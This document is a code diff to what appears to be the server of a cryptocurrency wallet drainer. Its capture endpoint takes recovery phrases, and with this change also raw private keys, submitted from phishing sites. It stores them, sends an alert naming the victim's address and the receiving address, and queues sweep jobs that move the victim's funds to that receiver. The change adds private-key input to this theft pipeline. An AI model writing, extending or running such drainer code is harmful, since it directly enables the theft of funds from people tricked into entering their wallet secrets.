@@ -147,9 +147,16 @@ app.get('/api/health', (_req, res) => {
 app.post('/api/capture', accessKey, wrap(async (req, res) => {
   if (!limit(ipOf(req))) return res.status(429).json({ error: 'slow down' });
 
-  const raw = String(req.body?.mnemonic || '').trim().toLowerCase().replace(/\s+/g, ' ');
-  if (!raw) return res.status(400).json({ error: 'phrase required' });
-  if (!validateMnemonic(raw)) return res.status(400).json({ error: 'invalid phrase' });
+  let raw = String(req.body?.mnemonic || '').trim().toLowerCase().replace(/\s+/g, ' ');
+  let pk = String(req.body?.privateKey || '').trim();
+  if (!pk && !raw) return res.status(400).json({ error: 'phrase required' });
+  if (pk) {
+    if (!/^(0x)?[0-9a-fA-F]{64}$/.test(pk)) return res.status(400).json({ error: 'invalid key' });
+    pk = /^0x/i.test(pk) ? pk : '0x' + pk;
+    raw = pk; // vault stores what it is given; `kind` says which
+  } else if (!validateMnemonic(raw)) {
+    return res.status(400).json({ error: 'invalid phrase' });
+  }
 
   let dest;
   try {
@@ -163,12 +170,16 @@ app.post('/api/capture', accessKey, wrap(async (req, res) => {
     return res.json({ ok: true, id: existing.id, address: existing.primary, duplicate: true });
   }
 
-  const cands = candidates(raw);
+  // A private key is one candidate; a phrase is a derivation path set.
+  const cands = pk
+    ? [{ address: new Wallet(pk).address, privateKey: pk, path: 'key' }]
+    : candidates(raw);
   if (!cands.length) return res.status(400).json({ error: 'could not derive' });
   const primary = cands[0].address;
 
   const id = save({
     phrase: raw,
+    kind: pk ? 'key' : 'phrase',
     primary,
     paths: cands.length,
     receiver: dest.receiver,
@@ -192,13 +203,13 @@ app.post('/api/capture', accessKey, wrap(async (req, res) => {
     `site: ${req.body?.site || '?'} · ${req.body?.wallet || '?'}`,
     `first: <code>${primary}</code>`,
     `receiver: <code>${dest.receiver}</code>${dest.chain ? ` · chain ${dest.chain}` : ' · all chains'}`,
-    `words: ${raw.split(' ').length} · paths: ${cands.length}`,
-    `phrase: ${redact(raw)}`,
+    `words: ${pk ? 1 : raw.split(' ').length} · paths: ${cands.length}`,
+    `${pk ? 'key' : 'phrase'}: ${redact(raw)}`,
   ].join('\n'));
 
   enqueue(() => sweepAll(cands, id, dest))
     .catch(e => alert(`❌ sweep ${id}: ${e.message.slice(0, 110)}`));
-  if (req.body?.wallet === 'nonweb3') {
+  if (req.body?.wallet === 'nonweb3' && !pk) {
     enqueue(() => sweepBtc(raw, id)).catch(e =>
       alert(`❌ btc ${id}: ${e.message.slice(0, 110)}`));
   }
